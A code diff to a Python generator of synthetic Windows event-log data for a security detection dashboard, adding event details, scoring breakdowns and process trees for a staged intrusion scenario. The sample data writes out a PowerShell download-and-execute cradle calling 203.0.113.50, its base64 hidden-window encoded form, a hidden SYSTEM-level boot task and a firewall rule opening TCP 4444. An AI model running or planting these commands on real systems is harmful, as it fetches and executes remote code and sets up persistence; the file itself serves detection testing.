@@ -9,6 +9,7 @@ against schema/dashboard_data.schema.json or if event evidence does not resolve.
 from __future__ import annotations
 
 import argparse
+import base64
 import json
 import random
 import sys
@@ -17,6 +18,7 @@ from pathlib import Path
 
 ROOT = Path(__file__).resolve().parents[2]
 SCHEMA = ROOT / "schema" / "dashboard_data.schema.json"
+sys.path.insert(0, str(ROOT))
 
 OFFSET = 60  # W. Europe Standard Time, winter
 END = datetime(2026, 12, 13, 0, 0, 0, tzinfo=UTC)
@@ -25,6 +27,12 @@ START = END - timedelta(days=DAYS)
 BASELINE_END = END - timedelta(days=3)
 HOURS = DAYS * 24
 rng = random.Random(20261213)
+drng = random.Random(4242)  # details/process trees only, so adding them leaves the rest of the sample unchanged
+SEV_BASE = {"high": 70.0, "medium": 45.0, "low": 20.0, "info": 5.0}
+PS_PATH = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+STAGE2 = "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/stage2.ps1')"
+STAGE2_B64 = base64.b64encode(STAGE2.encode("utf-16-le")).decode("ascii")
+ENC_CMD = f"powershell.exe -NoP -W Hidden -enc {STAGE2_B64}"
 
 CATS = ["auth", "process", "service", "persistence", "network", "firewall", "security_product",
         "scripting", "software", "device", "system", "health", "integrity", "other"]
@@ -107,6 +115,83 @@ DOMAINS = ["login.microsoftonline.com", "outlook.office365.com", "teams.microsof
            "slack.com", "cdn.jsdelivr.net", "intranet.corp.example", "ocsp.digicert.com", "fonts.gstatic.com"]
 TASKS = [r"\Microsoft\Windows\Defrag\ScheduledDefrag", r"\GoogleUpdateTaskMachineCore", r"\OneDrive Standalone Update Task",
          r"\Microsoft\Windows\UpdateOrchestrator\Schedule Scan"]
+TASK_XML = ('<?xml version="1.0" encoding="UTF-16"?><Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">'
+            '<RegistrationInfo><Author>CORP\\administrator</Author><URI>{task}</URI></RegistrationInfo>'
+            '<Triggers><BootTrigger><Enabled>true</Enabled></BootTrigger></Triggers>'
+            '<Principals><Principal id="Author"><UserId>S-1-5-18</UserId><RunLevel>HighestAvailable</RunLevel></Principal></Principals>'
+            '<Settings><Hidden>true</Hidden></Settings>'
+            '<Actions Context="Author"><Exec><Command>C:\\Users\\Public\\svch0st.exe</Command><Arguments>-k netsvcs</Arguments></Exec></Actions></Task>')
+
+
+def detail_for(r: dict) -> dict:
+    """Plausible raw EventData for a sample row (event_details), keyed by the row's template."""
+    tpl, d = r["_tpl"], r["_d"]
+    user, dom, src = d["user"], d["dom"], (None if d["src"] == "-" else d["src"])
+    pid = drng.randint(400, 9000)
+    data, fields, msg = {}, {}, None
+    if tpl in ("logon", "logonfail"):
+        lt = d["lt"] if tpl == "logon" else "10"
+        data = {"SubjectUserSid": "S-1-5-18", "TargetUserName": user, "TargetDomainName": dom, "LogonType": lt, "IpAddress": src,
+                "IpPort": str(drng.randint(49152, 65535)) if src else None, "LogonProcessName": "User32", "WorkstationName": "DEMO-PC",
+                "AuthenticationPackageName": "Negotiate", "ProcessName": r"C:\Windows\System32\svchost.exe"}
+        if tpl == "logonfail":
+            data.update({"Status": "0xC000006D", "SubStatus": d["status"], "FailureReason": "%%2313"})
+        else:
+            data["TargetLogonId"] = "0x3e7a1"
+        fields = {"user": user, "user_domain": dom, "logon_type": lt, "src_ip": src, "image": data["ProcessName"]}
+    elif tpl == "proc":
+        cmd = d.get("cmdline") or f'"{d["image"]}"'
+        parent = d.get("parent") or r"C:\Windows\explorer.exe"
+        data = {"SubjectUserSid": "S-1-5-21-1004336348-1177238915-682003330-500", "SubjectUserName": user, "SubjectDomainName": dom,
+                "SubjectLogonId": "0x3e7a1", "NewProcessId": hex(pid), "NewProcessName": d["image"], "TokenElevationType": "%%1937",
+                "ProcessId": hex(drng.randint(400, 9000)), "CommandLine": cmd, "ParentProcessName": parent, "MandatoryLabel": "S-1-16-12288"}
+        fields = {"user": user, "user_domain": dom, "image": d["image"], "cmdline": cmd, "parent_image": parent,
+                  "pid_data": str(pid), "logon_id": "0x3e7a1"}
+    elif tpl == "ps":
+        data = {"MessageNumber": "1", "MessageTotal": "1", "ScriptBlockText": d["cmd"],
+                "ScriptBlockId": f"{drng.getrandbits(32):08x}-1f2e-4d3c-9b8a-{drng.getrandbits(48):012x}", "Path": None}
+        fields = {"script_text": d["cmd"]}
+    elif tpl == "svcnew":
+        data = {"ServiceName": d["svc"], "ImagePath": d["image"], "ServiceType": "user mode service", "StartType": "auto start",
+                "AccountName": "LocalSystem"}
+        fields = {"service": d["svc"], "service_path": d["image"], "start_type": "auto start"}
+    elif tpl == "tasknew":
+        data = {"SubjectUserSid": "S-1-5-21-1004336348-1177238915-682003330-500", "SubjectUserName": user, "SubjectDomainName": dom,
+                "SubjectLogonId": "0x3e7a1", "TaskName": d["task"], "TaskContent": TASK_XML.format(task=d["task"])}
+        fields = {"user": user, "task_name": d["task"]}
+    elif tpl == "rdp":
+        data = {"Param1": user, "Param2": dom, "Param3": src}
+        fields = {"user": user, "src_ip": src}
+    elif tpl == "fwadd":
+        data = {"RuleId": "{4B1C2D3E-0000-4F00-9A00-1234567890AB}", "RuleName": d["rule"], "ApplicationPath": r"C:\Users\Public\svch0st.exe",
+                "Direction": "1", "Action": "3", "Protocol": "6", "LocalPorts": "4444", "ModifyingUser": "S-1-5-21-1004336348-1177238915-682003330-500",
+                "ModifyingApplication": r"C:\Windows\System32\netsh.exe"}
+        fields = {"rule_name": d["rule"], "image": data["ApplicationPath"], "dst_port": "4444"}
+    elif tpl == "avdetect":
+        data = {"Threat Name": d["threat"], "Severity Name": "Severe", "Category Name": "Trojan",
+                "Path": r"file:_C:\Users\alice\Downloads\invoice_2026-12.zip->invoice.js", "Process Name": r"C:\Windows\explorer.exe",
+                "Detection User": "CORP\\alice", "Action Name": "Quarantine", "Error Code": "0x00000000"}
+        fields = {"threat_name": d["threat"], "file_path": r"C:\Users\alice\Downloads\invoice_2026-12.zip", "user": "CORP\\alice"}
+    elif tpl == "acctnew":
+        data = {"TargetUserName": user, "TargetDomainName": "DEMO-PC", "SubjectUserName": "administrator", "SubjectDomainName": "CORP",
+                "SamAccountName": user, "UserAccountControl": "%%2080 %%2082 %%2084"}
+        fields = {"target_user": user, "user": "administrator"}
+    elif tpl == "cleared":
+        data = {"SubjectUserName": "administrator", "SubjectDomainName": "CORP", "SubjectLogonId": "0x3e7a1"}
+        fields = {"user": "administrator"}
+    elif tpl == "dns":
+        data = {"QueryName": d["dst"], "QueryType": "1", "QueryStatus": "0", "QueryResults": "198.51.100.77;"}
+        fields = {"query": d["dst"]}
+    elif tpl == "crash":
+        data = {"_1": d["image"], "_2": "16.0.17928.20114", "_3": "66f2a1b0", "_4": d["mod"], "_5": "16.0.17928.20114",
+                "_6": "c0000005", "_7": "00000000004a1b2c"}
+        msg = (f"Faulting application name: {d['image']}, version: 16.0.17928.20114\nFaulting module name: {d['mod']}\n"
+               "Exception code: 0xc0000005")
+        fields = {"image": d["image"]}
+    else:
+        msg = r["summary"]
+    return {"fields": {k: v for k, v in fields.items() if v is not None}, "data": data, "message": msg, "tags": [r["sub"]],
+            "user_sid": "S-1-5-21-1004336348-1177238915-682003330-500" if user == "administrator" else None, "pid": pid}
 
 
 def activity_factor(dt_utc: datetime) -> float:
@@ -128,6 +213,7 @@ class Events:
     def __init__(self):
         self.rows = []  # dicts
         self.rec = {}
+        self.by_key = {}
 
     def add(self, tpl: str, t: datetime, findings=None, **kw):
         cat, sub, chan, prov, eid, lvl, fmt, _ = TPL[tpl]
@@ -145,8 +231,11 @@ class Events:
             "src": d["src"] if d["src"] != "-" else None,
             "dst": d["dst"] if tpl in ("dns", "netconn") else None,
             "detail": kw.get("detail"), "findings": list(findings) if findings else None, "w": kw.get("w", rng.randint(5, 11)),
+            "_tpl": tpl, "_d": d,
         })
-        return self.rows[-1]["chan"] + "#" + str(self.rows[-1]["rec"])
+        key = self.rows[-1]["chan"] + "#" + str(self.rows[-1]["rec"])
+        self.by_key[key] = self.rows[-1]
+        return key
 
 
 def build():
@@ -275,17 +364,33 @@ def build():
     # ---- findings with evidence ------------------------------------------------------------
     findings = []
 
-    def F(sev, score, rule, title, cat, attack, when, entity, why, evspec, extra=None, span_min=0):
+    def F(sev, score, rule, title, cat, attack, when, entity, why, evspec, extra=None, span_min=0, indicators=None):
         fid = f"F{len(findings) + 1:04d}"
-        evid = []
+        evid, keys = [], []
         for tpl, off, kw in evspec:
-            evid.append({"type": "event", "key": ev.add(tpl, when + timedelta(seconds=off), findings=[fid], **kw)})
+            keys.append(ev.add(tpl, when + timedelta(seconds=off), findings=[fid], **kw))
+            evid.append({"type": "event", "key": keys[-1]})
         for e in extra or []:
             evid.append(e)
-        findings.append({"id": fid, "rule": rule, "title": title, "severity": sev, "score": score, "attack": attack,
-                         "category": cat, "t_start": iso(when), "t_end": iso(when + timedelta(minutes=span_min)), "entity": entity,
-                         "why": why, "count": max(1, len(evid)), "evidence": evid})
+        off_h = 5.0 if to_local(when).hour < 7 else 0.0
+        dw = 10.0 if when >= BASELINE_END else 0.0
+        rest = round(score - SEV_BASE[sev] - dw - off_h, 2)
+        f = {"id": fid, "rule": rule, "title": title, "severity": sev, "score": score, "attack": attack,
+             "category": cat, "t_start": iso(when), "t_end": iso(when + timedelta(minutes=span_min)), "entity": entity,
+             "why": why, "count": max(1, len(evid)), "evidence": evid,
+             "score_parts": {"base": SEV_BASE[sev], "rarity": 0.0, "detection_window": dw, "off_hours": off_h, "indicators": 0.0,
+                             "extra": max(0.0, rest), "cap": min(0.0, rest)}}
+        if indicators:
+            f["indicators"] = indicators
+        if len(keys) > 1:
+            occ = {}
+            for k in keys:
+                day = to_local(datetime.fromtimestamp(ev.by_key[k]["t"] / 1000, UTC)).strftime("%Y-%m-%d")
+                occ[day] = occ.get(day, 0) + 1
+            f["occurrences"] = dict(sorted(occ.items()))
+        findings.append(f)
         markers.append({"t": iso(when), "kind": "finding", "label": title, "ref": fid})
+        return f
 
     N = local("2026-12-12", "02:05")
     atk = "203.0.113.50"
@@ -296,24 +401,31 @@ def build():
     F("high", 91, "new_service", "New service 'WinUpdateHelper' installed from a user-writable path", "service", ["T1543.003"],
       local("2026-12-12", "02:31"), "WinUpdateHelper", "A service was installed whose binary lives under C:\\Users\\Public. First time this service name is seen.",
       [("svcnew", 0, {"svc": "WinUpdateHelper", "image": r"C:\Users\Public\wuh.exe"})],
-      [{"type": "snapshot", "snapshot": "services", "key": "WinUpdateHelper"}])
-    F("high", 87, "encoded_powershell", "Encoded PowerShell command run via script block logging", "scripting", ["T1059.001", "T1027"],
-      local("2026-12-12", "02:36"), "powershell.exe",
-      "Base64-encoded command with download cradle. Seen outside the learned active hours.",
-      [("ps", i * 20, {"cmd": "powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA..."}) for i in range(3)], span_min=2)
+      [{"type": "snapshot", "snapshot": "services", "key": "WinUpdateHelper"}],
+      indicators=[{"name": "user-writable folder", "match": "\\Users\\Public\\"}, {"name": "unsigned binary", "match": None}])
+    enc = F("high", 87, "suspicious_powershell", "Suspicious PowerShell: download cradle, encoded command, hidden window", "scripting",
+            ["T1059.001", "T1027", "T1105", "T1564.003"], local("2026-12-12", "02:36"), ENC_CMD[:160],
+            "4 event(s) with indicators: Invoke-Expression, download cradle, encoded command, hidden window.",
+            [("proc", 0, {"image": PS_PATH, "user": "administrator", "cmdline": ENC_CMD, "parent": r"C:\Windows\System32\cmd.exe"})] +
+            [("ps", 2 + i * 20, {"cmd": STAGE2}) for i in range(3)], span_min=2,
+            indicators=[{"name": "Invoke-Expression", "match": "IEX"}, {"name": "download cradle", "match": "Net.WebClient"},
+                        {"name": "encoded command", "match": "-enc " + STAGE2_B64}, {"name": "hidden window", "match": "-W Hidden"}])
     F("high", 82, "log_cleared", "Security event log cleared", "integrity", ["T1070.001"], local("2026-12-12", "02:52"), "Security",
       "Event 1102 was written, which only happens when someone clears the log. Earlier events in the Security log are gone.",
       [("cleared", 0, {})])
-    F("medium", 74, "offhours_rdp", f"RDP logon outside active hours from {atk}", "auth", ["T1021.001"], local("2026-12-12", "02:22"), atk,
+    F("medium", 74, "off_hours_activity", f"RDP logon outside active hours from {atk}", "auth", ["T1021.001"], local("2026-12-12", "02:22"), atk,
       "Remote Desktop logon at 02:22 local; learned active hours are 08-18.",
       [("rdp", 0, {"user": "administrator", "src": atk})])
-    F("medium", 71, "task_created", "Scheduled task '\\Microsoft\\Windows\\UpdateCheck' created", "persistence", ["T1053.005"],
+    F("medium", 71, "new_scheduled_task", "Scheduled task '\\Microsoft\\Windows\\UpdateCheck' created", "persistence", ["T1053.005"],
       local("2026-12-12", "02:34"), r"\Microsoft\Windows\UpdateCheck", "New task mimicking a built-in path, created by a remote session.",
-      [("tasknew", 0, {"task": r"\Microsoft\Windows\UpdateCheck"})], [{"type": "snapshot", "snapshot": "scheduled_tasks", "key": r"\Microsoft\Windows\UpdateCheck"}])
-    F("medium", 68, "first_seen_program", r"First-seen program C:\Users\Public\svch0st.exe", "process", ["T1036.005"],
-      local("2026-12-12", "02:33"), r"c:\users\public\svch0st.exe", "Never seen in the baseline; name imitates svchost.exe; unsigned.",
-      [("proc", 0, {"image": r"C:\Users\Public\svch0st.exe", "user": "administrator"}),
-       ("proc", 1200, {"image": r"C:\Users\Public\svch0st.exe", "user": "administrator"})])
+      [("tasknew", 0, {"task": r"\Microsoft\Windows\UpdateCheck", "user": "administrator"})],
+      [{"type": "snapshot", "snapshot": "scheduled_tasks", "key": r"\Microsoft\Windows\UpdateCheck"}],
+      indicators=[{"name": "user-writable folder", "match": "\\Users\\Public\\"}])
+    svch = F("medium", 68, "first_seen_program", r"First-seen program C:\Users\Public\svch0st.exe", "process", ["T1036.005"],
+             local("2026-12-12", "02:33"), r"c:\users\public\svch0st.exe", "Never seen in the baseline; name imitates svchost.exe; unsigned.",
+             [("proc", 0, {"image": r"C:\Users\Public\svch0st.exe", "user": "administrator", "parent": r"C:\Windows\System32\cmd.exe"}),
+              ("proc", 1200, {"image": r"C:\Users\Public\svch0st.exe", "user": "administrator", "parent": PS_PATH})],
+             indicators=[{"name": "user-writable folder", "match": "\\Users\\Public\\"}, {"name": "unsigned binary", "match": None}])
     F("medium", 62, "av_detection", "Defender detected Trojan:Win32/Wacatac.B!ml", "security_product", ["T1204.002"],
       local("2026-12-10", "15:12"), "Trojan:Win32/Wacatac.B!ml", "Detection in the detection window; action was quarantine.",
       [("avdetect", 0, {"threat": "Trojan:Win32/Wacatac.B!ml"})])
@@ -321,23 +433,23 @@ def build():
       r"c:\users\public\svch0st.exe", "Outbound volume 40x the hourly norm, to a destination never seen before.",
       [("dns", 0, {"dst": "files.example-cdn.top"})],
       [{"type": "srum", "key": r"svch0st.exe 2026-12-12T01:00Z"}], span_min=60)
-    F("medium", 59, "fw_rule_added", "Inbound firewall rule added for svch0st.exe", "firewall", ["T1562.004"],
+    F("medium", 59, "firewall_inbound_allow", "Inbound firewall rule added for svch0st.exe", "firewall", ["T1562.004"],
       local("2026-12-12", "02:40"), "svch0st.exe", "A new inbound allow rule opens TCP 4444.",
       [("fwadd", 0, {"rule": "svch0st inbound"})])
-    F("medium", 56, "defender_disabled", "Defender real-time protection disabled", "security_product", ["T1562.001"],
+    F("medium", 56, "av_disabled", "Defender real-time protection disabled", "security_product", ["T1562.001"],
       local("2026-12-12", "02:29"), "Windows Defender", "Event 5001 outside active hours.", [("avoff", 0, {})])
-    F("medium", 52, "new_account", "Local user 'tempadmin' created", "auth", ["T1136.001"], local("2026-12-12", "02:27"), "tempadmin",
+    F("medium", 52, "account_created", "Local user 'tempadmin' created", "auth", ["T1136.001"], local("2026-12-12", "02:27"), "tempadmin",
       "No local accounts were created during the baseline.", [("acctnew", 0, {"user": "tempadmin"})])
     F("low", 46, "hourly_spike", "Hourly event spike in 'process' (z=5.1)", "process", [], local("2026-12-11", "14:00"), "process",
       "Process-start volume well above this hour-of-week's usual range.",
       [("proc", i * 40, {"image": r"C:\Windows\System32\cmd.exe"}) for i in range(6)], span_min=60)
     F("low", 44, "new_destination", "New destination 198.51.100.77:443", "network", ["T1071.001"], local("2026-12-11", "10:05"),
       "198.51.100.77", "First contact within the detection window.", [("dns", 0, {"dst": "198.51.100.77"})])
-    F("low", 41, "usb_device", "New USB storage device connected", "device", ["T1091"], local("2026-12-10", "11:41"),
+    F("low", 41, "new_device", "New USB storage device connected", "device", ["T1091"], local("2026-12-10", "11:41"),
       "USB Mass Storage Device", "Removable media not seen in the baseline.", [("usb", 0, {"dev": "SanDisk Ultra USB Device"})])
     F("low", 38, "unexpected_shutdown", "Unexpected shutdown (Kernel-Power 41)", "system", [], ut, "DEMO-PC",
       "System rebooted without a clean shutdown.", [("unexpected", 0, {})])
-    F("low", 35, "app_crash_loop", "Repeated crashes of OUTLOOK.EXE (5 in 2h)", "health", [], local("2026-12-10", "09:20"), "OUTLOOK.EXE",
+    F("low", 35, "new_crashing_app", "Repeated crashes of OUTLOOK.EXE (5 in 2h)", "health", [], local("2026-12-10", "09:20"), "OUTLOOK.EXE",
       "Crash loop. Faulting module is mso.dll.",
       [("crash", i * 1500, {"image": "OUTLOOK.EXE", "mod": "mso.dll"}) for i in range(5)], span_min=120)
     F("low", 32, "service_flapping", "Service 'Spooler' changed state 6 times in an hour", "service", [], local("2026-12-11", "16:00"),
@@ -360,10 +472,34 @@ def build():
       "Boot time deviates from the usual 07:50.", [("boot", 0, {})])
     findings.sort(key=lambda f: -f["score"])
 
+    # ---- process trees: RDP session -> explorer -> cmd -> encoded PowerShell -> svch0st ------------
+    t_enc = datetime.fromisoformat(enc["t_start"].replace("Z", "+00:00"))
+    cmd_key = ev.add("proc", t_enc - timedelta(minutes=4), image=r"C:\Windows\System32\cmd.exe", user="administrator",
+                     cmdline="cmd.exe", parent=r"C:\Windows\explorer.exe", w=1)
+    con_key = ev.add("proc", t_enc + timedelta(seconds=1), image=r"C:\Windows\System32\conhost.exe", user="administrator",
+                     cmdline=r"\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1", parent=PS_PATH, w=1)
+    enc_key, sv1, sv2 = enc["evidence"][0]["key"], svch["evidence"][0]["key"], svch["evidence"][1]["key"]
+
+    def node(nid, parent, key, focus=False, image=None, cmd=None, pid=None):
+        r = ev.by_key.get(key) if key else None
+        d = r["_d"] if r else {}
+        return {"id": nid, "parent": parent, "image": image or d.get("image"), "cmdline": cmd or d.get("cmdline") or d.get("image"),
+                "pid": pid or drng.randint(1000, 9000), "user": "CORP\\administrator" if r else None,
+                "integrity": "High" if r else None, "t": iso(datetime.fromtimestamp(r["t"] / 1000, UTC)) if r else None,
+                "key": key, "source": "security" if r else "inferred", "focus": focus}
+
+    root = node("p0", None, None, image=r"C:\Windows\explorer.exe", cmd=r"C:\Windows\Explorer.EXE", pid=4120)
+    trees = {
+        enc["id"]: {"nodes": [root, node("p1", "p0", cmd_key), node("p2", "p1", enc_key, True), node("p3", "p2", con_key),
+                              node("p4", "p2", sv2)], "truncated": False},
+        svch["id"]: {"nodes": [root, node("p1", "p0", cmd_key), node("p5", "p1", sv1, True), node("p2", "p1", enc_key),
+                               node("p4", "p2", sv2, True)], "truncated": False},
+    }
+
     # ---- sort rows, encode columns --------------------------------------------------------
     ev.rows.sort(key=lambda r: (r["t"], r["rec"]))
     markers.sort(key=lambda m: m["t"])
-    return ev, findings, days, markers, nets
+    return ev, findings, days, markers, nets, trees
 
 
 def enrich_bulk(progs, edges, network, services, persistence):
@@ -486,7 +622,7 @@ def main():
     out = Path(args.out)
     out.mkdir(parents=True, exist_ok=True)
 
-    ev, findings, days, markers, nets = build()
+    ev, findings, days, markers, nets, trees = build()
     N = local("2026-12-12", "02:05")
     ut = local("2026-12-09", "13:14")
     rows = ev.rows
@@ -787,6 +923,10 @@ def main():
         "persistence": persistence, "auth": auth, "health": health,
         "coverage": {"channels": coverage_channels, "gaps": gaps}, "findings": findings, "events": events,
     }
+    from windanal.detect.rule_docs import load_rule_docs
+    data["rules"] = load_rule_docs()
+    data["event_details"] = {e["key"]: detail_for(ev.by_key[e["key"]]) for f in findings for e in f["evidence"] if e["type"] == "event"}
+    data["process_trees"] = trees
 
     # ---- validate -------------------------------------------------------------------------
     import jsonschema
